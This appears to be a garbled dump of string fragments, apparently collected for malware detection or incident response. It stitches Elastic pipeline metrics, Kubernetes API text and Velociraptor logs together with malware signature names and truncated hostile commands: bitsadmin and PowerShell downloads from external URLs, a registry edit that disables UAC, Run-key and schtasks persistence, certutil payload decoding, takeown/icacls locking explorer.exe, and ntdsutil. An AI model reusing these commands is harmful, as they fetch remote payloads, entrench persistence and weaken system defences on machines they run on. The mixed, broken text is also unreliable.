+      1 oduct/TR "cmd /c bitsadmin /transfer SunOne /Download /PRIORITY HIGH http://\System /v EnableLUA /t REG_DWORD /d 0 /f/notify.php?adds=cmd /c reg.exe ADD HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v 
+      1 od":{"histogram":{"count":406,"max":61026303300,"mean":8987327274.630543,"median":2008988800,"min":73795200,"p75":10004842225,"p95":54977788989.99993,"p99":61022771138,"p999":61026303300,"stddev":14847489116.986765}},"events_pipeline_published_total":131,"events_pipeline_total":131,"received_events_count":{"histogram":{"count":407,"max":512,"mean":17.737100737100736,"median":5,"min":1,"p75":16,"p9
+      1 objws.Run CommandMoveTo, 0, Trueobjws.Run cermoveComand, 0, Trueobjws.Run certutilComand & AllUsersProfile & 
+      1 = objWMIService.Get("Win32_Process")Ransom:Win32/Mole.PA!MTB
+      1 obj.Name must be provided to ApplyList of ValidatingAdmissionPolicy.&MutatingWebhookConfigurationList{&ValidatingAdmissionPolicyBinding{<REDACTED-B64>.k8s.api.apps.v1beta1.Deploymentio.k8s.api.apps.v1beta2.Deploymentio.k8s.api.apps.v1beta2.ReplicaSetCertificateSigningRequestConditionbrief reason for the request stateItems is a list of schema objects.&ExemptPriorityLevelConfiguration{&PriorityLevel
+      1 &oard content...cmd.exe /c schtasks /create /tn "MicrosoftEdgeUpdateTaskMachine" /tr "\"Task not found, using UAC bypass to create...HTML data capturedBehavior:Win32/Mamadut.HX
+      1 o5-c86a-4376-8726-5deb14c335ab":{"events_pipeline_published_total":1,"events_pipeline_total":1,"winlog-windows_sysmon_operational-4ad4c335-c86a-4376-8726-5deb14c335ab::winlog-windows_sysmon_operational-4ad4c335-c86a-4376-8726-5deb14c335ab":{"batch_read_period":{"histogram":{"count":118,"max":46016927200,"mean":3480085782.2033896,"median":1388139850,"min":73795200,"p75":3003024375,"p95":15007049005
+      1 o00000000certutil-f-decodehex"!random!.hex""!random!.exe"takeown/fc:\windows\explorer.exeicacls.exec:\windows\explorer.exe/deny*s-1-1-0:ffor%%iin(d:,e:,f:,g:,q:,w:,e:,r:,t:,y:,u:,i:,o:,p:,s:,h:,x:,y:,z:)do(takeown/a/r/dy/f%%istart\"!random!.exe"-nobanner-accepteula-r-s-q%%i
+      1 ;Nz/c schtasks /Create /TN "WinUpdateSvc" /TR/
+      1 ;Nz/c schtasks /
+      1  NULL AS ={"level":"info","msg":"Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s","time":"2026-12-07T04:24:15Z"}
+      1 >nulbitsadmin/cancel
+      1 %">nul2>&1certutil-decode-f"%~f0""%_
+      1 %">nul2>&1certutil-decode-f"%_
+      1 nts_pipeline_total":35,"winlog-system_security-b8e28bec-b6c6-4bc5-828d-28b152c871d6::winlog-system_security-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"batch_read_period":{"histogram":{"count":248,"max":8004899700,"mean":1921765025,"median":1189109000,"min":42202000,"p75":2053799300,"p95":4571504239.999984,"p99":7513211979.99999,"p999":8004899700,"stddev":1329974347.053836}},"events_pipeline_published
+      1 ntryfa<olecompobjfobjinfofmicrosoftequation3.0dsequationequation.39q\[zzdqxv41f<1sqd>r1sfl!@cmd.exe/cbitsadmin/transfer8/downloadhttp://www.yktime.cn/
+      1 ntdsutilU]
+      1 \ntdsutil.exe
+      1 ntdsutil.exe
+      1  \ntdsutilB
+      1 nschtasks /create /tn "microstartapp" /tr "%s" /sc onlogon /rl highest /fs
+      1 \!#NRI:ARTEXWebShellRequest.A
+      1 -NoProfile -ExecutionPolicy Bypass -Command "(Invoke-WebRequest -Uri '-
+      1 nmgmts:").Get("Win32_Process").Create MicrosoftCDT2022, Null
+      1 nLen = ActiveDocument.Content.EndSet rContent = ActiveDocument.Range(1, nLen)fs0.WriteLine (rContent).Run "cmd.exe /c certutil -decode %temp%\\
+      1 nGet_Data "5af2eb858f456f2d5a723b14e43c1174"objWMIService.ExecQuery("Select * from Win32_ComputerSystem", , 48)objWMIService.ExecQuery("SELECT * FROM Win32_Processor", "WQL", _("winmgmts:\\" & dotSplace & "\root\cimv2")"TargetedEmployees180821.xlsm" Then= CreateObject("WScript.Network")= Environ("Temp") & "\Details.dat"= Environ("Temp") & "\TEDetails.dat"= Environ("Temp") & "\IncDetails.log"
+      1 ng...certutil-url
+      1 Nfile1.txt -Destination C:\file2.txtInvoke-WebRequest -Uri
+      1     "New-Service",
